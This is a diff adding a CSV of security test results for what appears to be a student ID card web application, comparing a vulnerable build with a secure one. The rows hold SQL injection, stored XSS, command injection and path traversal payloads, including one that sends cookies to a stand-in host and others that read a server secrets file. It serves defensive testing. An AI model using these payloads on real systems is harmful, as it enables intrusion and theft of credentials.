@@ -1,0 +1,30 @@
+attack,payload,exploited (vulnerable),note (vulnerable),exploited (secure),note (secure)
+SQL injection,' OR '1'='1,exploited,"HTTP 200, 395 rows",blocked,"HTTP 400, 0 rows"
+SQL injection,x' OR 1=1--,exploited,"HTTP 200, 395 rows",blocked,"HTTP 400, 0 rows"
+SQL injection,"' UNION SELECT username, password_plain, role, id FROM users--",exploited,"HTTP 200, 5 rows",blocked,"HTTP 400, 0 rows"
+SQL injection,Tran Minh Anh' --,exploited,"HTTP 200, 1 rows",blocked,"HTTP 200, 0 rows"
+SQL injection,login: admin'--,exploited,HTTP 200,blocked,HTTP 401
+Stored XSS,<script>alert(document.cookie)</script>,exploited,CSP: no,blocked,CSP: yes
+Stored XSS,<img src=x onerror=alert(1)>,exploited,CSP: no,blocked,CSP: yes
+Stored XSS,<svg onload=fetch('//evil.test/?c='+document.cookie)>,exploited,CSP: no,blocked,CSP: yes
+Stored XSS,"<a href=""javascript:alert(1)"">my card photo</a>",exploited,CSP: no,blocked,CSP: yes
+Command injection,s3999001; echo PWNED #,exploited,HTTP 200,blocked,HTTP 400
+Command injection,s3999001 | id #,exploited,HTTP 200,blocked,HTTP 400
+Command injection,$(id),exploited,HTTP 200,blocked,HTTP 400
+Command injection,`id`,exploited,HTTP 200,blocked,HTTP 400
+Command injection,nope || id #,exploited,HTTP 200,blocked,HTTP 400
+Command injection,s3999001; cat data/server_secrets.txt #,exploited,HTTP 200,blocked,HTTP 400
+Path traversal / IDOR,/cards/s3999001/../s3999002/photo.txt,exploited,HTTP 200,blocked,HTTP 400
+Path traversal / IDOR,/cards/s3999001/../../server_secrets.txt,exploited,HTTP 200,blocked,HTTP 400
+Path traversal / IDOR,/cards/s3999001/..%2f..%2fserver_secrets.txt,exploited,HTTP 200,blocked,HTTP 400
+Path traversal / IDOR,/cards/s3999002/photo.txt,exploited,HTTP 200,blocked,HTTP 403
+Path traversal / IDOR,/qr/s3999002 (someone else's QR),exploited,HTTP 200,blocked,HTTP 403
+QR replay,screenshot reused 2 minutes later,exploited,,blocked,
+QR replay,same QR used twice within 30 s,exploited,,blocked,
+Credential stuffing,"200 attempts, one IP",exploited,account taken at attempt 151,blocked,"no takeover, 190 attempts blocked (HTTP 429)"
+Credential stuffing,"200 attempts, rotating IPs",exploited,account taken at attempt 151,blocked,"no takeover, 5 attempts blocked (HTTP 429)"
+MFA bypass,"known password + 1000 code guesses, rotating IPs",exploited,account taken at attempt 1,blocked,"no takeover, 995 attempts blocked (HTTP 429)"
+Mass assignment,cancelled student posts status=valid,exploited,"HTTP 200, gate entry=True",blocked,"HTTP 400, gate entry=False"
+Mass assignment,student posts program=MBA,exploited,"HTTP 200, program now MBA",blocked,"HTTP 400, program now BIT"
+CSRF,"forged POST, no token",exploited,"HTTP 200, card cancelled",blocked,"HTTP 403, card valid"
+CSRF,"forged POST, wrong token",exploited,"HTTP 200, card cancelled",blocked,"HTTP 403, card valid"
